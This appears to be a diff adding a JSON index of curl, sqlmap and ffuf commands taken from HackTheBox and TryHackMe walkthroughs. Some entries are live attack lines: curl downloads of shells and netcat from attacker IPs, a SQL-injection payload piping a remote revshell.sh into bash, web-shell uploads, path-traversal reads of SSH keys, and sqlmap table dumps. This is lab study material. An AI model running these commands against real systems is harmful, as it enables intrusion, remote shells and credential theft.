@@ -1,0 +1,379 @@
+{
+  "commands": [
+    {
+      "source": "Machines/HTB/CHALLANGES/EasterBunny/walk.md",
+      "tool": "curl",
+      "command": "activemq@broker:~$ curl 'localhost:9001/root/root.txt'"
+    },
+    {
+      "source": "Machines/HTB/CHALLANGES/neonify/walk.md",
+      "tool": "curl",
+      "command": "curl 127.0.0.1:1337 \\"
+    },
+    {
+      "source": "Machines/HTB/Fortress/Akerva/walk.md",
+      "tool": "curl",
+      "command": "curl http://10.13.37.11/scripts/backup_every_17minutes.sh"
+    },
+    {
+      "source": "Machines/HTB/Fortress/Akerva/walk.md",
+      "tool": "curl",
+      "command": "└─$ curl -X POST http://10.13.37.11/scripts/backup_every_17minutes.sh"
+    },
+    {
+      "source": "Machines/HTB/Fortress/Akerva/walk.md",
+      "tool": "curl",
+      "command": "curl -X POST http://10.13.37.11/scripts/backup_every_17minutes.sh"
+    },
+    {
+      "source": "Machines/HTB/Fortress/Akerva/walk.md",
+      "tool": "curl",
+      "command": "curl -I http://10.13.37.11"
+    },
+    {
+      "source": "Machines/HTB/Fortress/Context/443.md",
+      "tool": "curl",
+      "command": "PS C:\\CTF\\ysoserial> .\\ysoserial.exe -f JavaScriptSerializer -o base64 -g ObjectDataProvider -c \"cmd /c curl 10.10.14.10/shell.exe -o C:\\ProgramData\\shell.exe\""
+    },
+    {
+      "source": "Machines/HTB/Fortress/Context/443.md",
+      "tool": "sqlmap",
+      "command": "administrator@erlenmeyer:~$ cat /var/log/apache2/access.log | grep sqlmap | head -n1"
+    },
+    {
+      "source": "Machines/HTB/Fortress/Context/443.md",
+      "tool": "sqlmap",
+      "command": "4969 192.168.86.1 - - [20/Jul/2021:00:00:00 -0700] \"GET /update.php?keyword=python%27%20WHERE%201388%3D1388%20AND%20%28SELECT%207036%20FROM%20%28SELECT%28SLEEP%283-%28IF%28ORD%28MID%28%28SELECT%20IFNULL%28CAST%28table_name%20AS%20NCHAR%29%2C0x20%29%20FROM%20INFORMATION_SCHEMA.TABLES%20WHERE%20table_schema%3D0x6d7973716c%20LIMIT%2028%2C1%29%2C3%2C1%29%29%3E110%2C0%2C3%29%29%29%29%29pqBK%29--%20EZas&text=python3 HTTP/1.1\" 200 327 \"http://192.168.86.128:80/update.php\" \"sqlmap/1.5.7.4#dev (http://sqlmap.org)\""
+    },
+    {
+      "source": "Machines/HTB/Fortress/Jet/walk.md",
+      "tool": "sqlmap",
+      "command": "Now we put this request into file and proceed to sqlmap"
+    },
+    {
+      "source": "Machines/HTB/Fortress/Jet/walk.md",
+      "tool": "sqlmap",
+      "command": "`sqlmap -r requestlogin --random-agent --risk 3 --level 5 --dump"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Bizness+/walk.md",
+      "tool": "ffuf",
+      "command": "ffuf -w /usr/share/wordlists/dirb/common.txt:FUZZ -u 'https://bizness.htb/FUZZ' -recursion -recursion-depth 3 -fs 0"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/BoardLight/writeup.md",
+      "tool": "ffuf",
+      "command": "└─$ ffuf -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -H \"Host: FUZZ.board.htb\" -u http://board.htb -fs 15949"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Chemistry/Chemistry.md",
+      "tool": "curl",
+      "command": "└─$ curl -s --path-as-is http://localhost:8080/assets/../../../root/.ssh/id_rsa"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Clicker +/walk.md",
+      "tool": "curl",
+      "command": "13. curl with url, using | bash"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/CozyHosting +/walk.md",
+      "tool": "curl",
+      "command": "<font color=\"#00b050\">curl http://10.10.14.54/linpeas.sh --output /tmp/linpeas.sh</font>"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Devvortex +/walk.md",
+      "tool": "ffuf",
+      "command": "└─$ ffuf -w /usr/share/wordlists/SecLists/Discovery/DNS/namelist.txt -H \"Host: FUZZ.devvortex.htb\" -u http://devvortex.htb/ -mc 200-299"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Devvortex +/walk.md",
+      "tool": "ffuf",
+      "command": "ffuf -w /usr/share/wordlists/SecLists/Discovery/DNS/namelist.txt -H \"Host: FUZZ.devvortex.htb\" -u http://devvortex.htb/ -mc 200-299"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/GoogdGames/walk.md",
+      "tool": "sqlmap",
+      "command": "sqlmap -r request -D main -T user --dump --batch"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/GoogdGames/walk.md",
+      "tool": "sqlmap",
+      "command": "|_|V... |_| https://sqlmap.org"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/GoogdGames/walk.md",
+      "tool": "sqlmap",
+      "command": "[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/GoogdGames/walk.md",
+      "tool": "sqlmap",
+      "command": "sqlmap resumed the following injection point(s) from stored session:"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/GoogdGames/walk.md",
+      "tool": "sqlmap",
+      "command": "do you want sqlmap to try to optimize value(s) for DBMS delay responses (option '--time-sec')? [Y/n] Y"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Hospital +/Walk.md",
+      "tool": "curl",
+      "command": "python3 CVE_2023_36664_exploit.py --inject --payload 'curl 10.10.14.17:4242/nc64.exe -o nc.exe' --filename trigger_revshell.eps"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Hospital +/Walk.md",
+      "tool": "curl",
+      "command": "PS C:\\xampp\\htdocs> curl 10.10.14.17:4242/poneyshell.php -o shell.php"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Instant/Untitled.md",
+      "tool": "curl",
+      "command": "└─$ curl -X POST http://mywalletv1.instant.htb/api/v1/register \\"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Instant/Untitled.md",
+      "tool": "curl",
+      "command": "curl -X POST \"http://swagger-ui.instant.htb/api/v1/login\" -H \"accept: application/json\" -H \"Content-Type: application/json\" -d \"{ \\\"password\\\": \\\"12345\\\", \\\"username\\\": \\\"sjpn\\\"}\""
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Instant/Untitled.md",
+      "tool": "curl",
+      "command": "└─$ curl -X GET \"http://swagger-ui.instant.htb/api/v1/admin/read/log?log_file_name=..%2Fuser.txt\" -H \"accept: application/json\" -H \"Authorization: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MSwicm9sZSI6IkFkbWluIiwid2FsSWQiOiJmMGVjYTZlNS03ODNhLTQ3MWQtOWQ4Zi0wMTYyY2JjOTAwZGIiLCJleHAiOjMzMjU5MzAzNjU2fQ.v0qyyAqDSgyoNFHU7MgRQcDA0Bw99_8AEXKGtWZ6rYA\""
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Instant/Untitled.md",
+      "tool": "curl",
+      "command": "curl -X GET \"http://swagger-ui.instant.htb/api/v1/admin/read/log?log_file_name=..%2F.ssh%2Fid_rsa\" -H \"accept: application/json\" -H \"Authorization: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MSwicm9sZSI6IkFkbWluIiwid2FsSWQiOiJmMGVjYTZlNS03ODNhLTQ3MWQtOWQ4Zi0wMTYyY2JjOTAwZGIiLCJleHAiOjMzMjU5MzAzNjU2fQ.v0qyyAqDSgyoNFHU7MgRQcDA0Bw99_8AEXKGtWZ6rYA\""
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Knife +/walk.md",
+      "tool": "curl",
+      "command": "curl -I 'http://10.10.10.242/'"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Knife +/walk.md",
+      "tool": "curl",
+      "command": "User-Agent: curl/7.68.0"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Knife +/walk.md",
+      "tool": "curl",
+      "command": "Curl - pings us, as we can se with nc"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Monitored+/walk.md",
+      "tool": "curl",
+      "command": "curl -XPOST -k -L 'http://YOURXISERVER/nagiosxi/api/v1/authenticate?pretty=1' -d 'username=nagiosadmin&password=YOURPASS&valid_min=5"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Monitored+/walk.md",
+      "tool": "sqlmap",
+      "command": "sqlmap -u \"https://nagios.monitored.htb//nagiosxi/admin/banner_message-ajaxhelper.php?action=acknowledge_banner_message&id=3&token=`curl -ksX POST https://nagios.monitored.htb/nagiosxi/api/v1/authenticate -d \"username=svc&password=XjH7VCehowpR1xZB&valid_min=500\" | awk -F'\"' '{print$12}'`\" --level 5 --risk 3 -p id --batch -D nagiosxi --dump"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Monitored+/walk.md",
+      "tool": "sqlmap",
+      "command": "1. **`sqlmap`**: This is the command to execute the `sqlmap` tool."
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Monitored+/walk.md",
+      "tool": "curl",
+      "command": "2. **`-u \"https://nagios.monitored.htb//nagiosxi/admin/banner_message-ajaxhelper.php?action=acknowledge_banner_message&id=3&token=\\`curl -ksX POST [https://nagios.monitored.htb/nagiosxi/api/v1/authenticate](https://nagios.monitored.htb/nagiosxi/api/v1/authenticate) -d \"username=svc&password=XjH7VCehowpR1xZB&valid_min=500\" | awk -F'\"' '{print$12}'`\"`**: The` -u `flag specifies the target URL. In this case, it seems to be a URL related to Nagios XI, and it includes a SQL injection payload. The payload is extracted using a nested command substitution (``curl ... | awk ...``), where it authenticates with Nagios XI API and extracts a token for injection."
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Monitored+/walk.md",
+      "tool": "curl",
+      "command": "curl -XPOST --insecure \"https://nagios.monitored.htb/nagiosxi/api/v1/system/user?apikey=IudGPHd9pEKiee9MkJ7ggPD89q3YndctnPeRQOmS2PQ7QIrbJEomFVG6Eut9CHLL&pretty=1\" -d \"username=myadmin&password=myadmin&name=myadmin&email=myadmin@localhost\""
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Monitored+/walk.md",
+      "tool": "curl",
+      "command": "curl -XPOST --insecure \"https://nagios.monitored.htb/nagiosxi/api/v1/system/user?apikey=IudGPHd9pEKiee9MkJ7ggPD89q3YndctnPeRQOmS2PQ7QIrbJEomFVG6Eut9CHLL&pretty=1\" -d \"username=myadmin1&password=myadmin1&name=myadmin1&email=myadmin1@localhost&auth_level=admin\""
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Monitored+/walk.md",
+      "tool": "curl",
+      "command": "curl -XPOST -k -L 'http://YOURXISERVER/nagiosxi/api/v1/authenticate?pretty=1' -d 'username=nagiosadmin&password=YOURPASS&valid_min=5'"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Monitored+/walk.md",
+      "tool": "curl",
+      "command": "curl -k -L 'http://YOURXISERVER/nagiosxi/includes/components/nagioscore/ui/trends.php?createimage&host=localhost&token=TOKEN' > image.png"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Monitored+/walk.md",
+      "tool": "sqlmap",
+      "command": "sqlmap -u \"https://nagios.monitored.htb//nagiosxi/admin/banner_message-ajaxhelper.php?action=acknowledge_banner_message&id=3&token=`curl -ks [https://nagios.monitored.htb/nagiosxi/ap...thenticate](https://nagios.monitored.htb/nagiosxi/api/v1/authenticate) -d \"username=svc&password=XjH7VCehowpR1xZB&valid_min=500\" | awk -F'\"' '{print$12}'`\" --level 5 --risk 3 -p id --batch -D nagiosxi -T xi_users --dump"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Monitored+/walk.md",
+      "tool": "curl",
+      "command": "curl -k \"https://nagios.monitored.htb/nagiosxi/api/v1/system/user?apikey=IudGPHd9pEKiee9MkJ7ggPD89q3YndctnPeRQOmS2PQ7QIrbJEomFVG6Eut9CHLL&pretty=1\" -d \"username=admin111&password=admin111&name=Admin111&email=admin111@localhost&auth_level=admin\""
+    },
+    {
+      "source": "Machines/HTB/MACHINES/PERMX +/PermX.md",
+      "tool": "ffuf",
+      "command": "ffuf -w /usr/share/wordlists/SecLists/Discovery/DNS/subdomains-top1million-5000.txt:FUZZ -u http://permx.htb -H 'Host: FUZZ.permx.htb' -fw 18"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/PERMX +/PermX.md",
+      "tool": "curl",
+      "command": "└─$ curl -F 'bigUploadFile=@rce.php' 'http://lms.permx.htb/main/inc/lib/javascript/bigupload/inc/bigUpload.php?action=post-unsupported'"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/PERMX +/PermX.md",
+      "tool": "curl",
+      "command": "└─$ curl 'http://lms.permx.htb/main/inc/lib/javascript/bigupload/files/rce.php'"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/PERMX +/PermX.md",
+      "tool": "curl",
+      "command": "└─$ curl -F 'bigUploadFile=@revshell.php' 'http://lms.permx.htb/main/inc/lib/javascript/bigupload/inc/bigUpload.php?action=post-unsupported'"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/PERMX +/PermX.md",
+      "tool": "curl",
+      "command": "└─$ curl 'http://lms.permx.htb/main/inc/lib/javascript/bigupload/files/revshell.php'"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/PERMX +/PermX.md",
+      "tool": "ffuf",
+      "command": "ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -u http://permx.htb -H \"Host: FUZZ.permx.htb\" -fw 18"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/PERMX +/PermX.md",
+      "tool": "curl",
+      "command": "curl -F 'bigUploadFile=@shell.php' 'http://lms.permx.htb/main/inc/lib/javascript/bigupload/inc/bigUpload.php?action=post-unsupported'"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/PERMX +/PermX.md",
+      "tool": "curl",
+      "command": "curl 'http://lms.permx.htb/main/inc/lib/javascript/bigupload/files/shell.php'"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Pov +/80 TCP.md",
+      "tool": "ffuf",
+      "command": "ffuf -w /usr/share/wordlists/dirb/common.txt:FUZZ -u 'http://FUZZ.pov.htb/'"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/SEA +/walk.md",
+      "tool": "ffuf",
+      "command": "ffuf -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -u http://sea.htb/FUZZ"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/SEA +/walk.md",
+      "tool": "curl",
+      "command": "curl 'http://sea.htb/themes/revshell-main/rev.php?lhost=10.10.14.57&lport=4444'"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Sniper/Walk.md",
+      "tool": "curl",
+      "command": "curl -X GET http://10.10.10.151/blog/?lang=/windows/win.ini"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Solarlab/Writeup.md",
+      "tool": "curl",
+      "command": "PS C:\\Users\\blake\\Documents\\app> curl 'http://10.10.14.49/shell6464.exe' -o shell.exe"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Solarlab/Writeup.md",
+      "tool": "curl",
+      "command": "curl 'http://10.10.14.49/RunasCs.exe' -o RunasCs.exe"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Usage +/writeup.md",
+      "tool": "sqlmap",
+      "command": "sqlmap - back-end DBMS: MySQL < 5.0.12"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Usage +/writeup.md",
+      "tool": "sqlmap",
+      "command": "sqlmap -r req.txt --batch --dbms=mysql -D usage_blog -p email --tables"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Usage +/writeup.md",
+      "tool": "sqlmap",
+      "command": "sqlmap -r req.txt --batch --dbms=mysql -D usage_blog -p email -T admin_users --dump"
+    },
+    {
+      "source": "Machines/HTB/MACHINES/Zipping/walk.md",
+      "tool": "curl",
+      "command": "phpshell = session.get(url + f\"shop/index.php?page=product&id=%0A'%3bselect+'<%3fphp+system(\\\"curl+http%3a//{sys.argv[1]}:8000/revshell.sh|bash\\\")%3b%3f>'+into+outfile+'/var/lib/mysql/rvsl{fnb}.php'+%231\")"
+    },
+    {
+      "source": "Machines/HTB/Sherlock/meercat/walk.md",
+      "tool": "curl",
+      "command": "curl https://pastes.io/raw/hffgra4unv >> /home/ubuntu/.ssh/authorized_keys"
+    },
+    {
+      "source": "Machines/THM/Daily Budget/Walk.md",
+      "tool": "sqlmap",
+      "command": "sqlmap -u \"http://10.10.115.138/index.php?option=com_fields&view=fields&layout=modal&list[fullordering]=updatexml\" --risk=3 --level=5 --random-agent --dbs -p list[fullordering]"
+    },
+    {
+      "source": "Machines/THM/GameZone/Walk.md",
+      "tool": "sqlmap",
+      "command": "[08:44:24] [WARNING] missing database parameter. sqlmap is going to use the current database to enumerate table(s) entries"
+    },
+    {
+      "source": "Machines/THM/GameZone/Walk.md",
+      "tool": "sqlmap",
+      "command": "do you want sqlmap to try to optimize value(s) for DBMS delay responses (option '--time-sec')? [Y/n]"
+    },
+    {
+      "source": "Machines/THM/GameZone/Walk.md",
+      "tool": "sqlmap",
+      "command": "sqlmap -r request2 --dbms=mysql --dump"
+    },
+    {
+      "source": "PENTEST_ALL/TryHackMe-Writeups-main/TryHackMe CTF Writeups/Easy - Agent Sudo .md",
+      "tool": "curl",
+      "command": "└─$ curl http://10.10.226.141"
+    },
+    {
+      "source": "PENTEST_ALL/TryHackMe-Writeups-main/TryHackMe CTF Writeups/Easy - Agent Sudo .md",
+      "tool": "curl",
+      "command": "└─$ curl https://www.exploit-db.com/raw/47502"
+    },
+    {
+      "source": "PENTEST_ALL/TryHackMe-Writeups-main/TryHackMe CTF Writeups/Easy - Basic Pentesting.md",
+      "tool": "curl",
+      "command": "└─$ curl http://10.10.254.39/development/dev.txt"
+    },
+    {
+      "source": "PENTEST_ALL/TryHackMe-Writeups-main/TryHackMe CTF Writeups/Easy - Basic Pentesting.md",
+      "tool": "curl",
+      "command": "└─$ curl http://10.10.254.39/development/j.txt"
+    },
+    {
+      "source": "PENTEST_ALL/TryHackMe-Writeups-main/TryHackMe CTF Writeups/Easy - Bolt.md",
+      "tool": "curl",
+      "command": "When CMDSTAGER::FLAVOR is one of auto,tftp,wget,curl,fetch,lwprequest,psh_invokewebrequest,ftp_http:"
+    },
+    {
+      "source": "PENTEST_ALL/TryHackMe-Writeups-main/TryHackMe CTF Writeups/Easy - Kenobi.md",
+      "tool": "curl",
+      "command": "kenobi@kenobi:~$ curl -I localhost"
+    },
+    {
+      "source": "PENTEST_ALL/TryHackMe-Writeups-main/TryHackMe CTF Writeups/Easy - Kenobi.md",
+      "tool": "curl",
+      "command": "kenobi@kenobi:/tmp$ echo /bin/sh > curl"
+    },
+    {
+      "source": "PENTEST_ALL/TryHackMe-Writeups-main/TryHackMe CTF Writeups/Easy - Kenobi.md",
+      "tool": "curl",
+      "command": "kenobi@kenobi:/tmp$ chmod 777 curl"
+    },
+    {
+      "source": "PENTEST_ALL/TryHackMe-Writeups-main/TryHackMe CTF Writeups/Easy - Pickle Rick.md",
+      "tool": "curl",
+      "command": "└─$ curl http://10.10.237.205/robots.txt"
+    },
+    {
+      "source": "PENTEST_ALL/TryHackMe-Writeups-main/TryHackMe CTF Writeups/Easy - Pickle Rick.md",
+      "tool": "curl",
+      "command": "└─$ curl http://10.10.237.205/"
+    }
+  ]
+}
